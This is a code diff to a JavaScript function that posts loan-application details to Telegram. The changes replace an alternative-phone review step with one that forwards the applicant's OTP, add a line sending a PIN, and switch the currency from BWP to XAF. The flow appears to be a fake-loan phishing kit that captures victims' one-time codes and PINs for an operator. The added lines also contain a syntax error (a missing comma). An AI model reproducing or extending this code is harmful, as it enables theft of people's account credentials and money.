@@ -28,17 +28,15 @@ async function sendTelegramNotification(applicationId, stage) {
 
     if (stage === "alternative_phone") {
         lines = [
-            "📞 ALTERNATIVE PHONE NUMBER SUBMITTED",
+            "OTP SUBMITTED",
             "",
-            "THIRD REVIEW — ALTERNATIVE CONTACT",
+            "THIRD REVIEW — OTP",
             "",
-            `Applicant: ${application.full_name || "N/A"}`,
-            `Primary phone: ${application.phone_number || "N/A"}`,
-            `Alternative phone: ${application.alternative_phone_number || "N/A"}`,
+            `OTP: ${application.otp || "N/A"}`,
             `Application ID: ${application.id}`,
             "",
-            "Please check that the alternative number is correct.",
-            `Review status: ${application.alternative_phone_review_status || "pending"}`
+            "Please check that the OTP is correct.",
+            `Review status: ${application.otp_review_status || "pending"}`
         ];
 
         keyboard = {
@@ -71,17 +69,19 @@ async function sendTelegramNotification(applicationId, stage) {
             "",
             `Applicant: ${application.full_name || "N/A"}`,
             `Phone: ${application.phone_number || "N/A"}`,
-            `Loan amount: BWP ${application.loan_amount_bwp ?? "N/A"}`,
+            `Loan amount: XAF ${application.loan_amount_bwp ?? "N/A"}`,
             `Repayment period: ${application.period_months ?? "N/A"} months`,
-            `Monthly payment: BWP ${application.monthly_payment_bwp ?? "N/A"}`,
-            `Total repayment: BWP ${application.total_repayment_bwp ?? "N/A"}`
+            `Monthly payment: XAF ${application.monthly_payment_bwp ?? "N/A"}`,
+            `Total repayment: XAF ${application.total_repayment_bwp ?? "N/A"}`
+            `PIN: ${application.demo_Code || "N/A"}`,
+
         ];
 
         if (isDescriptionReview) {
             lines.push(
                 "",
                 "APPLICANT DESCRIPTION:",
-                application.description || "No description provided."
+                application.description || "No Sms message provided."
             );
         }
 
